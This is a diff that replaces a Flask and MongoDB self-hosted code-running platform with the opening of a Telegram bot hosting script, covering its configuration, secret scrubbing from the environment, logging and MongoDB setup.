@@ -1,1139 +1,1677 @@
-"""
-CodeHost — self-hosted mini PaaS for running your own bots/APIs.
-MongoDB-backed, persistent across restarts. Auto-ping keeps Render awake.
-Proxy injects URL-rewriting shim so bot admin panels work correctly.
-
-FIXES:
-- Old .session files are wiped before every run so new STRING_SESSION works cleanly.
-- __pycache__ is cleared before every run to avoid stale bytecode.
-- All API responses carry Cache-Control: no-store so nothing is cached by browsers/proxies.
-"""
+# ==============================================
+# Project: Rajfflive Bot Pro
+# Owner: @rajfflive
+# Bot: @rtmxbot
+# Version: 6.0 - MongoDB Fixed
+# ==============================================
 
 import os
-import io
-import json
-import re
-import shutil
-import hmac
-import subprocess
+import pty
 import threading
-import time
-import zipfile
-import socket
 import uuid
-from datetime import datetime, timezone
-from pathlib import Path
+import select
+import json
+import time
+import signal
+import psutil
+import subprocess
+from datetime import datetime, timedelta
+from flask import Flask, request, render_template_string, jsonify
+import telebot
+from telebot import types
+import logging
+import re
+import zipfile as _zipfile
+from logging.handlers import RotatingFileHandler
 
-import requests
-from flask import (
-    Flask, request, session, redirect, url_for, render_template,
-    jsonify, send_file, abort, Response
+# ========== MONGODB SETUP ==========
+try:
+    from pymongo import MongoClient
+    MONGO_AVAILABLE = True
+except ImportError:
+    MONGO_AVAILABLE = False
+    print("⚠️ pymongo not installed, installing...")
+    os.system("pip install pymongo -q")
+    from pymongo import MongoClient
+    MONGO_AVAILABLE = True
+
+# ========== CONFIGURATION (Render Environment Variables) ==========
+# These credentials belong only to the hosting/control bot. Read them once,
+# then remove them from the parent process environment as well. This prevents
+# child scripts from inheriting or inspecting the control bot's token.
+BOT_TOKEN = os.environ.pop("BOT_TOKEN", "").strip()
+MAIN_ADMIN_ID = int(os.environ.get("MAIN_ADMIN_ID", "7981894574"))
+PORT = int(os.environ.get("PORT", 8080))
+BASE_DIR = os.getcwd()
+USER_DATA_DIR = os.path.join(BASE_DIR, "user_data")
+LOG_FILE = "bot.log"
+
+# MongoDB Configuration (Free MongoDB Atlas)
+MONGO_URI = os.environ.pop("MONGO_URI", "").strip()
+DB_NAME = os.environ.get("DB_NAME", "rajfflive_bot")
+
+# Do not leave other common credentials visible to hosted processes either.
+for _secret_name in (
+    "SESSION_SECRET",
+    "DATABASE_URL",
+    "TELEGRAM_BOT_TOKEN",
+    "API_KEY",
+    "SECRET_KEY",
+):
+    os.environ.pop(_secret_name, None)
+del _secret_name
+
+# Bot Info
+BOT_USERNAME = "@BOTHOSTINGBOT"
+OWNER_NAME = "~𝐑𝐀𝐉 !! 🪬"
+BOT_NAME = "ʀᴀᴊ ᴛᴇʀᴍᴜx ʙᴏᴛ"
+MAX_EDITOR_FILE_SIZE = 256 * 1024 * 1024
+
+# Create directories
+os.makedirs(USER_DATA_DIR, exist_ok=True)
+os.makedirs(os.path.join(BASE_DIR, "logs"), exist_ok=True)
+
+# ========== LOGGING SETUP ==========
+logging.basicConfig(
+    level=logging.INFO,
+    format='%(asctime)s - %(levelname)s - %(message)s',
+    handlers=[
+        RotatingFileHandler(
+            os.path.join(BASE_DIR, "logs", LOG_FILE),
+            maxBytes=5*1024*1024,
+            backupCount=3
+        ),
+        logging.StreamHandler()
+    ]
 )
-from pymongo import MongoClient, ASCENDING
-from pymongo.errors import ConnectionFailure
+logger = logging.getLogger(__name__)
 
-# --------------------------------------------------------------------------
-# Configuration
-# --------------------------------------------------------------------------
+# ========== CONNECT TO MONGODB ==========
+MONGO_ENABLED = False
+mongo_client = None
+db = None
+users_col = None
+admins_col = None
+stats_col = None
+sessions_col = None
+alerts_col = None
+files_col = None
 
-BASE_DIR = Path(__file__).resolve().parent
-DATA_DIR = Path(os.environ.get("DATA_DIR", BASE_DIR / "data"))
-PROJECTS_DIR = DATA_DIR / "projects"
+try:
+    logger.info(f"Connecting to MongoDB: {DB_NAME}")
+    mongo_client = MongoClient(MONGO_URI, serverSelectionTimeoutMS=10000)
+    mongo_client.admin.command('ping')
+    db = mongo_client[DB_NAME]
+    
+    # Create collections
+    users_col = db.users
+    admins_col = db.admins
+    stats_col = db.stats
+    sessions_col = db.sessions
+    alerts_col = db.alerts
+    files_col = db.files
+    
+    # Create indexes
+    users_col.create_index("user_id", unique=True)
+    admins_col.create_index("user_id", unique=True)
+    sessions_col.create_index("session_id", unique=True)
+    stats_col.create_index("timestamp")
+    files_col.create_index([("user_id", 1), ("filename", 1)], unique=True)
+    
+    MONGO_ENABLED = True
+    logger.info("✅ MongoDB connected successfully!")
+    
+    # Save main admin to MongoDB
+    admins_col.update_one(
+        {"user_id": MAIN_ADMIN_ID},
+        {"$set": {"username": "rajfflive", "role": "owner", "added_at": datetime.now()}},
+        upsert=True
+    )
+except Exception as e:
+    logger.error(f"❌ MongoDB connection failed: {e}")
+    logger.info("⚠️ Continuing with file-based storage...")
+    MONGO_ENABLED = False
 
-# Accept ADMIN_KEY or ADMIN_PASSWORD — both work
-ADMIN_KEY = (
-    os.environ.get("ADMIN_KEY")
-    or os.environ.get("ADMIN_PASSWORD")
-    or "change-me-admin-key"
-)
-MONGODB_URI = os.environ.get("MONGODB_URI", "")
+print("🔧 Configuration loaded:")
+print(f"   PORT: {PORT}")
+print(f"   BOT_TOKEN: {'Yes' if BOT_TOKEN else 'No'}")
+print(f"   MAIN_ADMIN_ID: {MAIN_ADMIN_ID}")
+print(f"   MongoDB: {'Enabled' if MONGO_ENABLED else 'Disabled'}")
+print(f"   Owner: {OWNER_NAME}")
+print(f"   Bot: {BOT_USERNAME}")
 
-MAX_LOG_BYTES = 2 * 1024 * 1024
-RUN_ENTRY_CANDIDATES = ["main.py", "bot.py", "app.py", "run.py", "server.py", "index.js"]
-BASE_PORT = 6000
-
-DATA_DIR.mkdir(parents=True, exist_ok=True)
-PROJECTS_DIR.mkdir(parents=True, exist_ok=True)
-
-# --------------------------------------------------------------------------
-# MongoDB setup
-# --------------------------------------------------------------------------
-
-_mongo_client = None
-_db = None
-
-
-def get_mongo():
-    global _mongo_client, _db
-    if _db is not None:
-        return _db
-    if not MONGODB_URI:
-        raise RuntimeError("MONGODB_URI env var is not set")
-    _mongo_client = MongoClient(MONGODB_URI, serverSelectionTimeoutMS=5000)
-    _mongo_client.admin.command("ping")
-    _db = _mongo_client["codehost"]
-    _db.projects.create_index("slug")
-    _db.files.create_index([("project_id", ASCENDING), ("path", ASCENDING)], unique=True)
-    _db.config.create_index("key", unique=True)
-    return _db
-
-
-def _config_get(key: str, default=None):
-    try:
-        doc = get_mongo().config.find_one({"key": key})
-        return doc["value"] if doc else default
-    except Exception:
-        return default
-
-
-def _config_set(key: str, value):
-    get_mongo().config.update_one({"key": key}, {"$set": {"value": value}}, upsert=True)
-
-
-# --------------------------------------------------------------------------
-# Stable SECRET_KEY from MongoDB
-# --------------------------------------------------------------------------
-
-def _get_or_create_secret_key() -> str:
-    env_key = os.environ.get("SECRET_KEY", "")
-    if env_key and env_key not in ("", "dev-insecure-secret-change-me"):
-        return env_key
-    try:
-        stored = _config_get("secret_key")
-        if stored:
-            return stored
-        new_key = uuid.uuid4().hex + uuid.uuid4().hex
-        _config_set("secret_key", new_key)
-        return new_key
-    except Exception:
-        return env_key or uuid.uuid4().hex
-
-
-SECRET_KEY = _get_or_create_secret_key()
-
-# --------------------------------------------------------------------------
-# Flask app
-# --------------------------------------------------------------------------
-
+# ========== INITIALIZE BOT ==========
+bot = telebot.TeleBot(BOT_TOKEN)
 app = Flask(__name__)
-app.config["SECRET_KEY"] = SECRET_KEY
-app.config["MAX_CONTENT_LENGTH"] = 50 * 1024 * 1024
-app.config["PERMANENT_SESSION_LIFETIME"] = 60 * 60 * 24 * 30
 
-RUNNING = {}
-RUNNING_LOCK = threading.Lock()
-_PORT_LOCK = threading.Lock()
-
-
-# --------------------------------------------------------------------------
-# No-cache headers on ALL responses
-# This prevents browsers and proxies from caching any API response.
-# --------------------------------------------------------------------------
-
-@app.after_request
-def apply_no_cache(response):
-    response.headers["Cache-Control"] = "no-store, no-cache, must-revalidate, max-age=0"
-    response.headers["Pragma"] = "no-cache"
-    response.headers["Expires"] = "0"
-    return response
-
-
-# --------------------------------------------------------------------------
-# Project helpers
-# --------------------------------------------------------------------------
-
-def project_dir(project_id: str) -> Path:
-    return PROJECTS_DIR / project_id
-
-
-def safe_join(root: Path, rel_path: str) -> Path:
-    rel_path = (rel_path or "").strip().lstrip("/")
-    candidate = (root / rel_path).resolve()
-    root_resolved = root.resolve()
-    if candidate != root_resolved and root_resolved not in candidate.parents:
-        abort(400, "Invalid path")
-    return candidate
-
-
-def log_path_for(project_id: str) -> Path:
-    return project_dir(project_id) / ".codehost_run.log"
-
-
-def _is_port_free(port: int) -> bool:
-    """Check if a TCP port is available on localhost."""
-    with socket.socket(socket.AF_INET, socket.SOCK_STREAM) as s:
-        s.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
-        try:
-            s.bind(("127.0.0.1", port))
-            return True
-        except OSError:
-            return False
-
-
-def _next_free_port() -> int:
-    """Find a port that is both unassigned in DB and free on the OS."""
-    with _PORT_LOCK:
-        db = get_mongo()
-        used_ports = {
-            p["internal_port"]
-            for p in db.projects.find({}, {"internal_port": 1})
-            if p.get("internal_port")
-        }
-        for port in range(BASE_PORT, BASE_PORT + 1000):
-            if port not in used_ports and _is_port_free(port):
-                return port
-        raise RuntimeError("No free ports available in range 6000–7000")
-
-
-# --------------------------------------------------------------------------
-# Session & cache cleanup — called before every project run
-# --------------------------------------------------------------------------
-
-def _clean_session_and_cache(pdir: Path, project_id: str):
-    """
-    Delete all Telethon/Pyrogram session files and Python bytecode caches
-    from the project directory.
-
-    WHY: If a STRING_SESSION is set as an env var, Telethon uses it to create
-    a new auth key. But if an old .session file also exists on disk, Telethon
-    or Pyrogram may load it instead — or Telegram detects two different auth
-    keys being used from different IPs and kills both with:
-      "The authorization key was used under two different IP addresses simultaneously."
-
-    Deleting .session / .session-journal / __pycache__ before every run ensures
-    only the current STRING_SESSION env var is used, so a fresh session is always
-    created cleanly.
-    """
-    deleted = []
-
-    # --- Telethon session files ---
-    for f in pdir.rglob("*.session"):
-        try:
-            f.unlink()
-            deleted.append(str(f.relative_to(pdir)))
-        except Exception:
-            pass
-
-    # --- Telethon session journal files ---
-    for f in pdir.rglob("*.session-journal"):
-        try:
-            f.unlink()
-            deleted.append(str(f.relative_to(pdir)))
-        except Exception:
-            pass
-
-    # --- Pyrogram session files ---
-    for f in pdir.rglob("*.session.db"):
-        try:
-            f.unlink()
-            deleted.append(str(f.relative_to(pdir)))
-        except Exception:
-            pass
-
-    # --- Python bytecode cache (avoids stale .pyc issues) ---
-    for cache_dir in pdir.rglob("__pycache__"):
-        try:
-            shutil.rmtree(cache_dir, ignore_errors=True)
-            deleted.append(str(cache_dir.relative_to(pdir)) + "/")
-        except Exception:
-            pass
-
-    if deleted:
-        _append_log(project_id, f"[session-clean] Removed stale files: {', '.join(deleted)}")
-    else:
-        _append_log(project_id, "[session-clean] No stale session/cache files found.")
-
-
-# --------------------------------------------------------------------------
-# File storage in MongoDB
-# --------------------------------------------------------------------------
-
-def mongo_save_file(project_id: str, rel_path: str, content: str):
-    get_mongo().files.update_one(
-        {"project_id": project_id, "path": rel_path},
-        {"$set": {"content": content, "updated_at": datetime.now(timezone.utc).isoformat()}},
-        upsert=True,
-    )
-
-
-def mongo_delete_file(project_id: str, rel_path: str):
-    get_mongo().files.delete_one({"project_id": project_id, "path": rel_path})
-
-
-def mongo_list_files(project_id: str):
-    return list(get_mongo().files.find(
-        {"project_id": project_id},
-        {"path": 1, "content": 1, "_id": 0},
-    ))
-
-
-def mongo_read_file(project_id: str, rel_path: str):
-    doc = get_mongo().files.find_one({"project_id": project_id, "path": rel_path})
-    return doc["content"] if doc else None
-
-
-def mongo_delete_all_files(project_id: str):
-    get_mongo().files.delete_many({"project_id": project_id})
-
-
-def _restore_project_to_disk(project_id: str):
-    pdir = project_dir(project_id)
-    pdir.mkdir(parents=True, exist_ok=True)
-    for doc in mongo_list_files(project_id):
-        # Never restore .session files — always use fresh STRING_SESSION from env
-        if doc["path"].endswith(".session") or doc["path"].endswith(".session-journal"):
-            continue
-        target = pdir / doc["path"]
-        target.parent.mkdir(parents=True, exist_ok=True)
-        try:
-            target.write_text(doc["content"], encoding="utf-8")
-        except Exception:
-            pass
-
-
-def _restore_all_on_startup():
-    try:
-        db = get_mongo()
-        for proj in db.projects.find({}, {"_id": 1}):
-            _restore_project_to_disk(proj["_id"])
-    except Exception as exc:
-        print(f"[startup] File restore skipped: {exc}")
-
-
-# --------------------------------------------------------------------------
-# Auto-ping (keeps Render free tier awake)
-# --------------------------------------------------------------------------
-
-PING_URL = os.environ.get("RENDER_EXTERNAL_URL") or os.environ.get("PING_URL", "")
-PING_INTERVAL = int(os.environ.get("PING_INTERVAL_SEC", "60"))
-
-
-def _auto_ping_worker():
-    if not PING_URL:
-        print("[auto-ping] Disabled — set RENDER_EXTERNAL_URL to enable")
-        return
-    url = f"{PING_URL.rstrip('/')}/healthz"
-    print(f"[auto-ping] Enabled — pinging {url} every {PING_INTERVAL}s (no sleep mode)")
-    while True:
-        try:
-            r = requests.get(url, timeout=10)
-            print(f"[auto-ping] OK {r.status_code}")
-        except Exception as exc:
-            print(f"[auto-ping] Error: {exc}")
-        time.sleep(PING_INTERVAL)
-
-
-threading.Thread(target=_auto_ping_worker, daemon=True).start()
-_restore_all_on_startup()
-
-# --------------------------------------------------------------------------
-# Auth
-# --------------------------------------------------------------------------
-
-
-def login_required(view):
-    def wrapped(*args, **kwargs):
-        if not session.get("authenticated"):
-            if request.path.startswith("/api/"):
-                return jsonify({"error": "unauthorized"}), 401
-            return redirect(url_for("login"))
-        return view(*args, **kwargs)
-    wrapped.__name__ = view.__name__
-    return wrapped
-
-
-@app.route("/login", methods=["GET", "POST"])
-def login():
-    if request.method == "POST":
-        key = (request.form.get("admin_key") or request.form.get("password") or "").strip()
-        if key and hmac.compare_digest(key, ADMIN_KEY):
-            session["authenticated"] = True
-            session.permanent = True
-            return redirect(url_for("dashboard"))
-        return render_template("login.html", error="Wrong password. Check your ADMIN_KEY env var on Render.")
-    return render_template("login.html", error=None)
-
-
-@app.route("/logout")
-def logout():
-    session.clear()
-    return redirect(url_for("login"))
-
-
-# --------------------------------------------------------------------------
-# Pages
-# --------------------------------------------------------------------------
-
-@app.route("/")
-@login_required
-def dashboard():
-    db = get_mongo()
-    projects = list(db.projects.find({}, sort=[("created_at", -1)]))
-    for p in projects:
-        p["id"] = p.pop("_id")
-        p["running"] = p["id"] in RUNNING
-    return render_template("dashboard.html", projects=projects)
-
-
-@app.route("/projects/<project_id>")
-@login_required
-def project_page(project_id):
-    db = get_mongo()
-    proj = db.projects.find_one({"_id": project_id})
-    if not proj:
-        abort(404)
-    project = dict(proj)
-    project["id"] = project.pop("_id")
-    project["running"] = project_id in RUNNING
-    ident = project.get("slug") or project_id
-    project["public_url"] = request.host_url.rstrip("/") + url_for("public_proxy_root", ident=ident)
-    return render_template("project.html", project=project)
-
-
-# --------------------------------------------------------------------------
-# API: projects CRUD
-# --------------------------------------------------------------------------
-
-SLUG_RE = re.compile(r"^[a-z0-9][a-z0-9-]{1,40}$")
-
-
-@app.route("/api/projects", methods=["POST"])
-@login_required
-def api_create_project():
-    data = request.get_json(force=True, silent=True) or {}
-    name = (data.get("name") or "New Project").strip()[:80] or "New Project"
-    project_id = uuid.uuid4().hex[:12]
-    pdir = project_dir(project_id)
-    pdir.mkdir(parents=True, exist_ok=True)
-
-    starter_content = (
-        "# Entry point for your project.\n"
-        "# Add your code here, then hit Run.\n\n"
-        "print(\"Hello from CodeHost!\")\n"
-    )
-    (pdir / "main.py").write_text(starter_content, encoding="utf-8")
-    mongo_save_file(project_id, "main.py", starter_content)
-
-    internal_port = _next_free_port()
-    db = get_mongo()
-
-    slug_base = re.sub(r"[^a-z0-9]+", "-", name.lower()).strip("-")[:40] or project_id
-    slug = slug_base
-    suffix = 1
-    while db.projects.find_one({"slug": slug}):
-        slug = f"{slug_base}-{suffix}"
-        suffix += 1
-
-    db.projects.insert_one({
-        "_id": project_id,
-        "name": name,
-        "entry_file": "main.py",
-        "github_url": None,
-        "env": {},
-        "status": "stopped",
-        "created_at": datetime.now(timezone.utc).isoformat(),
-        "slug": slug,
-        "internal_port": internal_port,
-    })
-    return jsonify({"id": project_id, "name": name}), 201
-
-
-@app.route("/api/projects/<project_id>/slug", methods=["POST"])
-@login_required
-def api_set_slug(project_id):
-    data = request.get_json(force=True, silent=True) or {}
-    slug = (data.get("slug") or "").strip().lower()
-    if not SLUG_RE.match(slug):
-        return jsonify({"error": "Use 2-40 lowercase letters, numbers or dashes"}), 400
-    db = get_mongo()
-    existing = db.projects.find_one({"slug": slug, "_id": {"$ne": project_id}})
-    if existing:
-        return jsonify({"error": "That public URL name is already taken"}), 400
-    db.projects.update_one({"_id": project_id}, {"$set": {"slug": slug}})
-    return jsonify({"ok": True, "slug": slug})
-
-
-@app.route("/api/projects/<project_id>", methods=["DELETE"])
-@login_required
-def api_delete_project(project_id):
-    _stop_process(project_id)
-    shutil.rmtree(project_dir(project_id), ignore_errors=True)
-    db = get_mongo()
-    db.projects.delete_one({"_id": project_id})
-    mongo_delete_all_files(project_id)
-    return jsonify({"ok": True})
-
-
-@app.route("/api/projects/<project_id>/rename", methods=["POST"])
-@login_required
-def api_rename_project(project_id):
-    data = request.get_json(force=True, silent=True) or {}
-    name = (data.get("name") or "").strip()[:80]
-    if not name:
-        return jsonify({"error": "name required"}), 400
-    get_mongo().projects.update_one({"_id": project_id}, {"$set": {"name": name}})
-    return jsonify({"ok": True})
-
-
-@app.route("/api/projects/<project_id>/entry", methods=["POST"])
-@login_required
-def api_set_entry(project_id):
-    data = request.get_json(force=True, silent=True) or {}
-    entry_file = (data.get("entry_file") or "").strip()
-    get_mongo().projects.update_one({"_id": project_id}, {"$set": {"entry_file": entry_file}})
-    return jsonify({"ok": True})
-
-
-# --------------------------------------------------------------------------
-# API: file browser / editor (MongoDB-backed)
-# --------------------------------------------------------------------------
-
-@app.route("/api/projects/<project_id>/files", methods=["GET"])
-@login_required
-def api_list_files(project_id):
-    docs = mongo_list_files(project_id)
-    files = sorted(
-        [{"path": d["path"], "size": len((d.get("content") or "").encode("utf-8"))} for d in docs],
-        key=lambda x: x["path"]
-    )
-    return jsonify({"files": files})
-
-
-@app.route("/api/projects/<project_id>/file", methods=["GET"])
-@login_required
-def api_read_file(project_id):
-    rel = request.args.get("path", "")
-    content = mongo_read_file(project_id, rel)
-    if content is None:
-        abort(404)
-    return jsonify({"path": rel, "content": content})
-
-
-@app.route("/api/projects/<project_id>/file", methods=["POST"])
-@login_required
-def api_write_file(project_id):
-    data = request.get_json(force=True, silent=True) or {}
-    rel = data.get("path", "")
-    content = data.get("content", "")
-    if not rel:
-        return jsonify({"error": "path required"}), 400
-    # Never store session files in MongoDB — they must always come from env vars
-    if rel.endswith(".session") or rel.endswith(".session-journal"):
-        return jsonify({"error": "Session files cannot be stored. Use STRING_SESSION env var instead."}), 400
-    mongo_save_file(project_id, rel, content)
-    target = safe_join(project_dir(project_id), rel)
-    target.parent.mkdir(parents=True, exist_ok=True)
-    target.write_text(content, encoding="utf-8")
-    return jsonify({"ok": True})
-
-
-@app.route("/api/projects/<project_id>/file", methods=["DELETE"])
-@login_required
-def api_delete_file(project_id):
-    rel = request.args.get("path", "")
-    mongo_delete_file(project_id, rel)
-    target = safe_join(project_dir(project_id), rel)
-    if target.exists():
-        target.unlink()
-    return jsonify({"ok": True})
-
-
-@app.route("/api/projects/<project_id>/upload", methods=["POST"])
-@login_required
-def api_upload_files(project_id):
-    pdir = project_dir(project_id)
-    pdir.mkdir(parents=True, exist_ok=True)
-    uploaded = request.files.getlist("files")
-    saved = []
-    skipped = []
-    for f in uploaded:
-        rel_path = f.filename or "file.txt"
-        # Skip session files — they must come from env vars only
-        if rel_path.endswith(".session") or rel_path.endswith(".session-journal"):
-            skipped.append(rel_path)
-            continue
-        content = f.read().decode("utf-8", errors="replace")
-        mongo_save_file(project_id, rel_path, content)
-        target = safe_join(pdir, rel_path)
-        target.parent.mkdir(parents=True, exist_ok=True)
-        target.write_text(content, encoding="utf-8")
-        saved.append(rel_path)
-    return jsonify({"ok": True, "saved": saved, "skipped": skipped})
-
-
-# --------------------------------------------------------------------------
-# API: GitHub import
-# --------------------------------------------------------------------------
-
-@app.route("/api/projects/<project_id>/github", methods=["POST"])
-@login_required
-def api_github_import(project_id):
-    data = request.get_json(force=True, silent=True) or {}
-    repo_url = (data.get("repo_url") or "").strip()
-    if not repo_url:
-        return jsonify({"error": "repo_url required"}), 400
-
-    import tempfile
-    with tempfile.TemporaryDirectory() as tmpdir:
-        try:
-            result = subprocess.run(
-                ["git", "clone", "--depth", "1", repo_url, tmpdir],
-                capture_output=True, text=True, timeout=120,
-            )
-        except Exception as exc:
-            return jsonify({"error": f"clone failed: {exc}"}), 500
-
-        if result.returncode != 0:
-            return jsonify({"error": result.stderr.strip() or "git clone failed"}), 400
-
-        mongo_delete_all_files(project_id)
-        pdir = project_dir(project_id)
-        pdir.mkdir(parents=True, exist_ok=True)
-
-        tmp_path = Path(tmpdir)
-        entry_file = None
-        for path in sorted(tmp_path.rglob("*")):
-            if path.is_dir() or ".git" in path.parts:
-                continue
-            # Skip session files from repos too
-            if path.name.endswith(".session") or path.name.endswith(".session-journal"):
-                continue
-            rel = str(path.relative_to(tmp_path))
-            try:
-                content = path.read_text(encoding="utf-8", errors="replace")
-            except Exception:
-                continue
-            mongo_save_file(project_id, rel, content)
-            target = pdir / rel
-            target.parent.mkdir(parents=True, exist_ok=True)
-            target.write_text(content, encoding="utf-8")
-            if entry_file is None and path.name in RUN_ENTRY_CANDIDATES:
-                entry_file = rel
-
-    db = get_mongo()
-    proj = db.projects.find_one({"_id": project_id}, {"slug": 1})
-    update_fields = {"github_url": repo_url, "entry_file": entry_file or "main.py"}
-
-    if proj and proj.get("slug") == project_id:
-        repo_name = repo_url.rstrip("/").split("/")[-1].replace(".git", "")
-        slug_base = re.sub(r"[^a-z0-9]+", "-", repo_name.lower()).strip("-")[:40] or project_id
-        slug = slug_base
-        suffix = 1
-        while db.projects.find_one({"slug": slug, "_id": {"$ne": project_id}}):
-            slug = f"{slug_base}-{suffix}"
-            suffix += 1
-        update_fields["slug"] = slug
-
-    db.projects.update_one({"_id": project_id}, {"$set": update_fields})
-    return jsonify({"ok": True, "entry_file": entry_file})
-
-
-# --------------------------------------------------------------------------
-# API: environment variables
-# --------------------------------------------------------------------------
-
-@app.route("/api/projects/<project_id>/env", methods=["GET"])
-@login_required
-def api_get_env(project_id):
-    proj = get_mongo().projects.find_one({"_id": project_id}, {"env": 1})
-    if not proj:
-        abort(404)
-    return jsonify({"env": proj.get("env", {})})
-
-
-@app.route("/api/projects/<project_id>/env", methods=["POST"])
-@login_required
-def api_set_env(project_id):
-    data = request.get_json(force=True, silent=True) or {}
-    env_vars = data.get("env", {})
-    if not isinstance(env_vars, dict):
-        return jsonify({"error": "env must be an object"}), 400
-    clean = {str(k): str(v) for k, v in env_vars.items() if k}
-    get_mongo().projects.update_one({"_id": project_id}, {"$set": {"env": clean}})
-    return jsonify({"ok": True})
-
-
-# --------------------------------------------------------------------------
-# Process execution: run / stop / logs
-# --------------------------------------------------------------------------
-
-def _append_log(project_id: str, message: str):
-    lp = log_path_for(project_id)
-    lp.parent.mkdir(parents=True, exist_ok=True)
-    stamp = datetime.now().strftime("%H:%M:%S")
-    with lp.open("a", encoding="utf-8") as fh:
-        fh.write(f"[{stamp}] {message}\n")
-    if lp.exists() and lp.stat().st_size > MAX_LOG_BYTES:
-        data = lp.read_bytes()[-MAX_LOG_BYTES:]
-        lp.write_bytes(data)
-
-
-def _stream_process_output(project_id: str, proc: subprocess.Popen):
-    try:
-        for line in iter(proc.stdout.readline, b""):
-            if not line:
-                break
-            text = line.decode("utf-8", errors="replace").rstrip("\n")
-            _append_log(project_id, text)
-    except Exception as exc:
-        _append_log(project_id, f"[log-reader-error] {exc}")
-    finally:
-        proc.wait()
-        code = proc.returncode
-        if code == 0:
-            _append_log(project_id, f"[process exited with code {code}]")
-        else:
-            _append_log(project_id, f"[ERROR] Process crashed! Exit code: {code}")
-            _append_log(project_id, f"[ERROR] Scroll up to see the traceback / error details.")
-        with RUNNING_LOCK:
-            RUNNING.pop(project_id, None)
-        _set_status(project_id, "stopped")
-
-
-def _set_status(project_id: str, status: str):
-    try:
-        get_mongo().projects.update_one({"_id": project_id}, {"$set": {"status": status}})
-    except Exception:
-        pass
-
-
-def _detect_entry(pdir: Path, configured: str | None) -> str | None:
-    if configured and (pdir / configured).exists():
-        return configured
-    for candidate in RUN_ENTRY_CANDIDATES:
-        if (pdir / candidate).exists():
-            return candidate
-    return None
-
-
-def _run_project_thread(project_id: str, entry_file: str, env_vars: dict, internal_port: int):
-    pdir = project_dir(project_id)
-    lp = log_path_for(project_id)
-    lp.write_text("")
-
-    _append_log(project_id, "Restoring project files from database ...")
-    _restore_project_to_disk(project_id)
-
-    # ── KEY FIX: wipe old session files so new STRING_SESSION works cleanly ──
-    # Without this, Telethon finds the old .session file on disk and Telegram
-    # detects two different auth keys from different IPs → kills the session.
-    _clean_session_and_cache(pdir, project_id)
-
-    run_env = os.environ.copy()
-    run_env.update(env_vars)
-    run_env["PYTHONUNBUFFERED"] = "1"
-    run_env["PORT"] = str(internal_port)
-    run_env["HOST"] = "0.0.0.0"
-
-    requirements = pdir / "requirements.txt"
-    if requirements.exists():
-        _append_log(project_id, "Installing dependencies from requirements.txt ...")
-        install = subprocess.run(
-            ["pip", "install", "--no-input", "-r", str(requirements)],
-            cwd=str(pdir), capture_output=True, text=True, env=run_env,
-        )
-        for line in (install.stdout + install.stderr).splitlines():
-            _append_log(project_id, line)
-        if install.returncode != 0:
-            _append_log(project_id, "[dependency install failed — attempting to run anyway]")
-
-    package_json = pdir / "package.json"
-    if entry_file.endswith(".js") and package_json.exists():
-        _append_log(project_id, "Installing npm dependencies ...")
-        npm_install = subprocess.run(
-            ["npm", "install", "--no-audit", "--no-fund"],
-            cwd=str(pdir), capture_output=True, text=True, env=run_env,
-        )
-        for line in (npm_install.stdout + npm_install.stderr).splitlines():
-            _append_log(project_id, line)
-
-    # Verify port is still free before starting; re-assign if another process grabbed it
-    if not _is_port_free(internal_port):
-        _append_log(project_id, f"[WARN] Port {internal_port} is in use — finding a free port...")
-        try:
-            new_port = _next_free_port()
-            get_mongo().projects.update_one({"_id": project_id}, {"$set": {"internal_port": new_port}})
-            internal_port = new_port
-            run_env["PORT"] = str(internal_port)
-            _append_log(project_id, f"Reassigned to port {internal_port}")
-        except RuntimeError as exc:
-            _append_log(project_id, f"[ERROR] {exc}")
-            with RUNNING_LOCK:
-                RUNNING.pop(project_id, None)
-            _set_status(project_id, "stopped")
-            return
-
-    cmd = ["node", entry_file] if entry_file.endswith(".js") else ["python3", entry_file]
-    _append_log(project_id, f"Starting: {' '.join(cmd)} on port {internal_port}")
-
-    try:
-        proc = subprocess.Popen(
-            cmd, cwd=str(pdir), env=run_env,
-            stdout=subprocess.PIPE, stderr=subprocess.STDOUT,
-        )
-    except Exception as exc:
-        _append_log(project_id, f"[failed to start process] {exc}")
-        with RUNNING_LOCK:
-            RUNNING.pop(project_id, None)
-        _set_status(project_id, "stopped")
-        return
-
-    with RUNNING_LOCK:
-        RUNNING[project_id] = {"proc": proc, "started_at": datetime.now(timezone.utc).isoformat()}
-    _set_status(project_id, "running")
-    _stream_process_output(project_id, proc)
-
-
-@app.route("/api/projects/<project_id>/run", methods=["POST"])
-@login_required
-def api_run_project(project_id):
-    if project_id in RUNNING:
-        return jsonify({"error": "already running"}), 400
-
-    db = get_mongo()
-    proj = db.projects.find_one({"_id": project_id})
-    if not proj:
-        abort(404)
-
-    pdir = project_dir(project_id)
-    pdir.mkdir(parents=True, exist_ok=True)
-    entry_file = _detect_entry(pdir, proj.get("entry_file"))
-    if not entry_file:
-        docs = mongo_list_files(project_id)
-        paths = [d["path"] for d in docs]
-        for candidate in RUN_ENTRY_CANDIDATES:
-            if candidate in paths:
-                entry_file = candidate
-                break
-    if not entry_file:
-        return jsonify({"error": "No entry file found"}), 400
-
-    env_vars = proj.get("env", {})
-    internal_port = proj.get("internal_port") or _next_free_port()
-
-    thread = threading.Thread(
-        target=_run_project_thread,
-        args=(project_id, entry_file, env_vars, internal_port),
-        daemon=True,
-    )
-    thread.start()
-    time.sleep(0.3)
-    return jsonify({"ok": True, "entry_file": entry_file})
-
-
-def _stop_process(project_id: str):
-    with RUNNING_LOCK:
-        entry = RUNNING.get(project_id)
-    if not entry:
+# Flask has a small default form-memory limit in newer versions. A pasted
+# source file is sent as one form field, so that default can reject large
+# files before the edit() route is reached.
+app.config["MAX_CONTENT_LENGTH"] = MAX_EDITOR_FILE_SIZE
+app.config["MAX_FORM_MEMORY_SIZE"] = None
+app.config["MAX_FORM_PARTS"] = None
+
+# ========== DATA STRUCTURES ==========
+edit_sessions = {}
+processes = {}
+input_wait = {}
+active_sessions = {}
+admins = set()
+user_stats = {}
+authorized_users = set()
+system_alerts = []
+MAX_ALERTS = 50
+
+# ========== MONGODB HELPER FUNCTIONS ==========
+def mongo_save_user(user_id, username, first_name=None):
+    if not MONGO_ENABLED:
         return False
-    proc = entry["proc"]
     try:
-        proc.terminate()
+        users_col.update_one(
+            {"user_id": user_id},
+            {
+                "$set": {
+                    "username": username,
+                    "first_name": first_name,
+                    "last_seen": datetime.now()
+                },
+                "$setOnInsert": {
+                    "first_seen": datetime.now(),
+                    "commands": 0
+                }
+            },
+            upsert=True
+        )
+        return True
+    except Exception as e:
+        logger.error(f"Mongo save user error: {e}")
+        return False
+
